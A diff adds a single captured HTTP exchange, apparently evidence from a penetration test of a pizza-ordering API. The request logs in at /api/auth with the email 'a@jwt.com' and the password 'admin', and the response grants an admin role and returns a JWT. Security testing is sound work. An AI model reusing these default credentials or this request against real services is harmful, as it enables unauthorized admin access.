@@ -1,0 +1,19 @@
+HttpRequestResponse{httpRequest=PUT /api/auth HTTP/1.1
+Host: pizza-service.smhulme.click
+User-Agent: pentest
+Content-Type: application/json
+Content-Length: 42
+Connection: close
+
+{"email":"a@jwt.com","password":"admin"}, httpResponse=HTTP/2 200 OK
+date: Tue, 08 Dec 2026 02:43:57 GMT
+content-type: application/json; charset=utf-8
+content-length: 304
+x-powered-by: Express
+access-control-allow-origin: *
+access-control-allow-methods: GET, POST, PUT, DELETE
+access-control-allow-headers: Content-Type, Authorization
+access-control-allow-credentials: true
+etag: W/"130-wtI7872XdL5lV7IVJ4Bbz5AWf40"
+
+{"user":{"id":1,"name":"常用名字","email":"a@jwt.com","roles":[{"role":"admin"}]},"token":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MSwibmFtZSI6IuW4uOeUqOWQjeWtlyIsImVtYWlsIjoiYUBqd3QuY29tIiwicm9sZXMiOlt7InJvbGUiOiJhZG1pbiJ9XSwiaWF0IjoxNzk2Njk3ODM3fQ.<REDACTED_SIGNATURE>"}, messageAnnotations=Annotations{comment='', highlightColor=NONE}}
